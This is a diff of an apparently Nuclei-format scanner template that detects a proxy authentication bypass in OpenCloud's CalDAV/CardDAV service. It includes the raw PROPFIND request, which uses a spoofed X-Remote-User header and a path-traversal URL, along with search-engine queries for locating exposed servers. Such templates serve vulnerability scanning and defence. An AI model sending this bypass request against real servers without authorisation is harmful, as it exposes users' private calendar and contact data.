@@ -1,5 +1,4 @@
 id: opencloud-caldav-auth-bypass
-
 info:
   name: OpenCloud >= 5.0.0 - Proxy Authentication Bypass to CalDAV/CardDAV
   author: k11h-de
@@ -18,20 +17,18 @@ info:
     cvss-score: 9.1
     cwe-id: CWE-290,CWE-647
   metadata:
-    verified: true
+    runzero-match: any(each(service["html.titles"]), {# matches "OpenCloud"})
+    fofa-query: title="opencloud"
     max-request: 2
-    vendor: opencloud-eu
     product: opencloud
     shodan-query: http.title:"opencloud"
-    fofa-query: title="opencloud"
-  tags: opencloud,auth-bypass,caldav,carddav,unauth,vuln
-
+    vendor: opencloud-eu
+    verified: true
+  tags: auth-bypass,caldav,carddav,opencloud,unauth,vuln
 variables:
   probe_user: "{{rand_text_alpha(8)}}"
   token: "{{rand_text_alpha(6)}}"
-
 flow: http(1) && http(2)
-
 http:
   - raw:
       - |
@@ -39,24 +36,21 @@ http:
         Host: {{Hostname}}
         X-Remote-User: {{probe_user}}
         Depth: 0
-
     matchers:
       - type: dsl
         dsl:
           - "status_code == 401"
         internal: true
-
   - raw:
       - |
         PROPFIND /archiver/..%2fcaldav/{{probe_user}}/?public-token={{token}} HTTP/1.1
         Host: {{Hostname}}
         X-Remote-User: {{probe_user}}
         Depth: 0
-
     matchers:
       - type: dsl
         dsl:
           - "status_code == 207"
           - 'contains(body, "multistatus")'
         condition: and
-# digest: 4b0a00483046022100d490d95ee96a87f954d2ed4118eecfce3a1661345a58dcb45b49360163320a63022100c8427b7f3e9c1c73c4d7871521e2c55358d5d5ca5715d98670c604dc545e8cc9:922c64590222798bb761d5b6d8e72950
+        # digest: 4b0a00483046022100d490d95ee96a87f954d2ed4118eecfce3a1661345a58dcb45b49360163320a63022100c8427b7f3e9c1c73c4d7871521e2c55358d5d5ca5715d98670c604dc545e8cc9:922c64590222798bb761d5b6d8e72950
